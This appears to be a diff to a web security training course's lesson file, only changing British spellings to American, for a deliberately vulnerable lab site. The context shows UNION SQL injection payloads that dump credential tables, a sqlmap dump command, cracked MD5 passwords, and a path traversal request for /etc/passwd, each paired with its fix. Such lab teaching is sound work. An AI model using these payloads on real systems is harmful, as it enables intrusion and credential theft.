@@ -297,7 +297,7 @@ window.LESSONS = [
   {
     id: "sqli-verbose", n: 6, topic: "SQLi", level: "Medium",
     title: "Verbose SQL injection: reading the database in the open",
-    objective: "Use the page's own error box and results table to count columns, then pull the table catalogue and every credential out of the database, one request at a time.",
+    objective: "Use the page's own error box and results table to count columns, then pull the table catalog and every credential out of the database, one request at a time.",
     intro: [
       "The Bill Lookup page prints its database errors raw. That turns injection into reading: error text is a roadmap (table names, column names, the query itself), and the results table will render whatever rows your query returns.",
       "Two mechanics first. The input sits inside a single-quoted string in a WHERE clause, so you close the quote, add SQL, and comment out the rest with '-- ' (dash dash space: the space makes '--' a comment, the trailing dash stops the browser from eating it). And the query selects seven columns: id, customerId, month, year, units, amount, status.",
@@ -319,18 +319,18 @@ window.LESSONS = [
         why: "When errors are not this chatty, ORDER BY is still a counting probe: the database tells you the width of the result set by refusing positions that do not exist.",
       },
       {
-        text: "Find which columns the page displays: fill every position with a number you will recognise.",
+        text: "Find which columns the page displays: fill every position with a number you will recognize.",
         where: "the Browser window, address bar",
         run: "GET /lookup?connection=' UNION SELECT 1,2,3,4,5,6,7-- -",
         expect: "One result row: 1 2 3 4 5 6 7, one number under each header (id, customerId, month, year, units, amount, status)",
         why: "Every column is displayed, so you can put extracted data anywhere in the row. UNION works here because your sub-SELECT returns the same number of columns as the original query.",
       },
       {
-        text: "Read the database's own catalogue: every table, then the users table's columns.",
+        text: "Read the database's own catalog: every table, then the users table's columns.",
         where: "the Browser window, address bar",
         run: "GET /lookup?connection=' UNION SELECT 1,table_name,3,4,5,6,7 FROM information_schema.tables WHERE table_schema='electra'-- -\nGET /lookup?connection=' UNION SELECT 1,column_name,3,4,5,6,7 FROM information_schema.columns WHERE table_name='users'-- -",
         expect: "First request: users, admins, bills, password_resets. Second: nine columns of users (address, created_at, customerId, email, id, name, password, remember_token, updated_at)",
-        why: "information_schema is the database's own catalogue: the schema is no longer a guess. You now know every table and every column name worth reading.",
+        why: "information_schema is the database's own catalog: the schema is no longer a guess. You now know every table and every column name worth reading.",
       },
       {
         text: "Dump the credentials: customers first, then staff.",
@@ -350,7 +350,7 @@ window.LESSONS = [
     hints: [
       "The '-- -' ending defeats two traps at once: '--' needs a space after it to be a comment, and the trailing dash stops the browser or input field from eating that space.",
       "If a UNION says the column count does not match, you are off by one: recount with ORDER BY (step 2) and pad with NULLs.",
-      "Production databases hide these errors behind generic pages; parameterised queries make the payloads inert either way (lesson 16).",
+      "Production databases hide these errors behind generic pages; parameterized queries make the payloads inert either way (lesson 16).",
     ],
   },
   {
@@ -388,7 +388,7 @@ window.LESSONS = [
     hints: [
       "SLEEP runs per row the condition is evaluated against: keep the probe anchored to one connection ID so you measure one sleep, not a dozen.",
       "Guess smarter than one letter at a time: ask WHERE substr(...) LIKE '4%' to test whole prefixes, or compare against the hash you dumped in lesson 6.",
-      "The fix is the same as every SQL injection lesson: parameterised queries. WAFs and input filters only slow an attacker down.",
+      "The fix is the same as every SQL injection lesson: parameterized queries. WAFs and input filters only slow an attacker down.",
     ],
   },
   {
@@ -413,7 +413,7 @@ window.LESSONS = [
         where: "the Console",
         cmd: "sqlmap -u \"http://electra.lab/lookup?connection=4100237811\" --batch --dbms=sqlite --technique=U --dump -T admins -C email,password",
         expect: "A table with both staff rows, plaintexts in brackets: a.deshmukh@electra.lab | 0192023a7bbd73250516f069df18b500 (admin123) and v.malone@electra.lab | 5fcfd41e547a12215b173ff47fdd3739 (trustno1)",
-        why: "sqlmap recognised the MD5s and ran its built-in dictionary against them. Verify rather than celebrate: both passwords you already had from lesson1's install-notes, which is exactly how you check a tool's claims.",
+        why: "sqlmap recognized the MD5s and ran its built-in dictionary against them. Verify rather than celebrate: both passwords you already had from lesson1's install-notes, which is exactly how you check a tool's claims.",
       },
       {
         text: "The blind endpoint (lesson 7) needs a different technique letter.",
@@ -432,7 +432,7 @@ window.LESSONS = [
   {
     id: "hashes", n: 9, topic: "Passwords", level: "Easy",
     title: "Cracking the stolen hashes",
-    objective: "Get every dumped hash into a file, recognise it as MD5, and crack most of the list with a wordlist you control, then extend it with what you already know.",
+    objective: "Get every dumped hash into a file, recognize it as MD5, and crack most of the list with a wordlist you control, then extend it with what you already know.",
     intro: [
       "The password values you dumped are 32 hex characters: that fingerprint is MD5. SHA-1 is 40, SHA-256 is 64, bcrypt starts with $2y$. Unsalted MD5 is not hashing for security: it is seconds of work on a laptop, because the same password always produces the same hash and there is nothing else to guess.",
       "The pipeline is three parts: a file of hashes, a wordlist of guesses, and a cracker that compares md5(word) against each hash. The grown-up tools (john, hashcat) do exactly that at machine speed.",
@@ -625,7 +625,7 @@ window.LESSONS = [
     hints: [
       "SLEEP runs per row the condition is evaluated against: keep the probe anchored to one id (as above) or the delay multiplies.",
       "Do this exercise late: from here on, customer logins are reset-<id> / massown, and original e-mails are gone.",
-      "The fix: parameterise the SET and the WHERE parts, never build SQL from request parameters, and take the record id from the session (lesson 4's fix).",
+      "The fix: parameterize the SET and the WHERE parts, never build SQL from request parameters, and take the record id from the session (lesson 4's fix).",
     ],
   },
   {
@@ -656,7 +656,7 @@ window.LESSONS = [
         where: "the Browser window, address bar",
         run: "GET /download?file=../../../../../../etc/passwd",
         expect: "The browser downloads passwd: root:x:0:0:root:/root:/bin/bash ... user:x:1000:1000::/home/user:/bin/bash",
-        why: "No path check at all: the only limit is what the app's user can read, and that includes its configuration, its data and other services' files. The fix: canonicalise the path and require it to stay under the uploads directory.",
+        why: "No path check at all: the only limit is what the app's user can read, and that includes its configuration, its data and other services' files. The fix: canonicalize the path and require it to stay under the uploads directory.",
       },
     ],
     hints: [
@@ -779,8 +779,8 @@ window.LESSONS = [
         why: "Small diffs are the point: security fixes that touch three files get reverted. One line, one class, one regression test.",
       },
       {
-        text: "Map your three to the classes. Every finding in this lab is one of: parameterised queries, output escaping, server-side authorisation, upload allow-listing, HttpOnly cookies, generic error pages, no writes over GET.",
-        expect: "Each of your three findings labelled with its class, and a note of which OTHER lessons the same one-line fix also neutralises",
+        text: "Map your three to the classes. Every finding in this lab is one of: parameterized queries, output escaping, server-side authorization, upload allow-listing, HttpOnly cookies, generic error pages, no writes over GET.",
+        expect: "Each of your three findings labeled with its class, and a note of which OTHER lessons the same one-line fix also neutralizes",
         why: "This is the difference between patching instances and fixing classes: the prepared statement you write for lesson 3 also ends lessons 6, 7 and 12.",
       },
       {
@@ -790,7 +790,7 @@ window.LESSONS = [
       },
     ],
     hints: [
-      "The neutraliser list from the course guide: prepared statements, output escaping, server-side authorisation, upload allow-listing, HttpOnly cookies, generic errors and no writes over GET would shut down this entire lab.",
+      "The neutralizer list from the course guide: prepared statements, output escaping, server-side authorization, upload allow-listing, HttpOnly cookies, generic errors and no writes over GET would shut down this entire lab.",
       "Write the regression test first: it should fail against the current build and pass after the diff.",
       "Close the report with the chain, not the list: recon to impact, one paragraph a manager can read.",
     ],
